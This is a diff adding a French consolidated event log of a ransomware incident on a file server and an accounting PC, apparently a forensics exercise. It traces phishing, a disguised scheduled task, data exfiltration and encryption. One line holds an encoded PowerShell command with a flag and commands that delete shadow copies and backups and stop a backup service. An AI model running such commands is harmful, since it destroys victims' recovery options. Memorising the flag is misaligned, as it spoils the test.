@@ -1,0 +1,28 @@
+# Journal consolidé — SRV-FICHIERS (Windows Server 2019) + PC-COMPTA-02
+# Export réalisé par le CERT-Seine le 28/11/2026 à 09:40
+# Horodatage : HEURE LOCALE du serveur (Europe/Paris, UTC+01:00)
+# Format : date heure [source/EventID] hôte | détails
+2026-11-27 16:42:09 [Exchange/Receive] MX01 | De: compta@duval-imprimerie-factures.example À: c.marchand@imprimerie-duval.example Objet: "URGENT : facture impayée n°2026-1127" PJ: Facture_Novembre_2026.pdf.js
+2026-11-27 16:58:40 [Security/4624] PC-COMPTA-02 | Ouverture de session c.marchand (type 2)
+2026-11-27 17:05:12 [Sysmon/11] PC-COMPTA-02 | FileCreate C:\Users\c.marchand\Downloads\Facture_Novembre_2026.pdf.js
+2026-11-27 17:05:29 [Sysmon/1] PC-COMPTA-02 | ProcessCreate wscript.exe "C:\Users\c.marchand\Downloads\Facture_Novembre_2026.pdf.js" Parent: explorer.exe
+2026-11-27 17:05:30 [Sysmon/22] PC-COMPTA-02 | DNSQuery cdn-factures.example -> 203.0.113.66
+2026-11-27 17:05:31 [Sysmon/3] PC-COMPTA-02 | NetworkConnect wscript.exe -> 203.0.113.66:443
+2026-11-27 17:05:33 [Sysmon/11] PC-COMPTA-02 | FileCreate C:\Users\c.marchand\AppData\Local\Temp\svch0st.js
+2026-11-27 17:05:34 [Sysmon/1] PC-COMPTA-02 | ProcessCreate wscript.exe //B //Nologo C:\Users\c.marchand\AppData\Local\Temp\svch0st.js
+2026-11-27 17:07:02 [Security/4625] SRV-FICHIERS | Échec d'ouverture de session administrateur depuis PC-COMPTA-02
+2026-11-27 17:07:05 [Security/4625] SRV-FICHIERS | Échec d'ouverture de session administrateur depuis PC-COMPTA-02
+2026-11-27 17:07:09 [Security/4624] SRV-FICHIERS | Ouverture de session svc_sauvegarde (type 3) depuis PC-COMPTA-02
+2026-11-27 17:09:47 [Sysmon/11] SRV-FICHIERS | FileCreate C:\ProgramData\Lynx\lockbox.js
+2026-11-27 17:10:02 [TaskScheduler/106] SRV-FICHIERS | Tâche créée "\Microsoft\Windows\MajPilotes" -> node.exe C:\ProgramData\Lynx\lockbox.js (déclencheur : 28/11/2026 03:12)
+2026-11-27 18:30:15 [Security/4634] PC-COMPTA-02 | Fermeture de session c.marchand
+2026-11-28 03:12:00 [TaskScheduler/200] SRV-FICHIERS | Exécution de la tâche "\Microsoft\Windows\MajPilotes"
+2026-11-28 03:12:04 [Sysmon/1] SRV-FICHIERS | ProcessCreate powershell.exe -nop -w hidden -enc IwAgAFIAQQBOAEMATwBOAHsAYwAwAHAAaQBlAHMAXwBkADAAbQBiAHIAZQBfAHMAdQBwAHAAcgBpAG0AZQBlAHMAfQANAAoAdgBzAHMAYQBkAG0AaQBuAC4AZQB4AGUAIABkAGUAbABlAHQAZQAgAHMAaABhAGQAbwB3AHMAIAAvAGEAbABsACAALwBxAHUAaQBlAHQAOwANAAoAdwBiAGEAZABtAGkAbgAgAGQAZQBsAGUAdABlACAAYwBhAHQAYQBsAG8AZwAgAC0AcQB1AGkAZQB0ADsADQAKAGIAYwBkAGUAZABpAHQAIAAvAHMAZQB0ACAAewBkAGUAZgBhAHUAbAB0AH0AIAByAGUAYwBvAHYAZQByAHkAZQBuAGEAYgBsAGUAZAAgAE4AbwA7AA0ACgBTAHQAbwBwAC0AUwBlAHIAdgBpAGMAZQAgAC0ATgBhAG0AZQAgACcAVgBlAGUAYQBtAEIAYQBjAGsAdQBwAFMAdgBjACcAIAAtAEYAbwByAGMAZQA=
+2026-11-28 03:12:09 [VSS/8224] SRV-FICHIERS | Le service de cliché instantané des volumes s'est arrêté
+2026-11-28 03:13:41 [Sysmon/3] SRV-FICHIERS | NetworkConnect node.exe -> 203.0.113.66:443 (14,2 Go envoyés)
+2026-11-28 03:13:58 [Sysmon/1] SRV-FICHIERS | ProcessCreate node.exe C:\ProgramData\Lynx\lockbox.js --chiffrer
+2026-11-28 03:13:58 [Lynx/interne] SRV-FICHIERS | >> début du chiffrement (C:\Partage, D:\Compta)
+2026-11-28 03:16:40 [Lynx/interne] SRV-FICHIERS | >> fin du chiffrement : 1 384 fichiers
+2026-11-28 03:16:41 [Sysmon/11] SRV-FICHIERS | FileCreate C:\Partage\LISEZ-MOI_LYNX.txt
+2026-11-28 03:16:45 [Sysmon/23] SRV-FICHIERS | FileDelete C:\ProgramData\Lynx\lockbox.js (récupéré par le CERT dans la corbeille VSS orpheline)
+2026-11-28 07:52:10 [Security/4624] SRV-FICHIERS | Ouverture de session j.duval (type 10) — découverte de l'incident
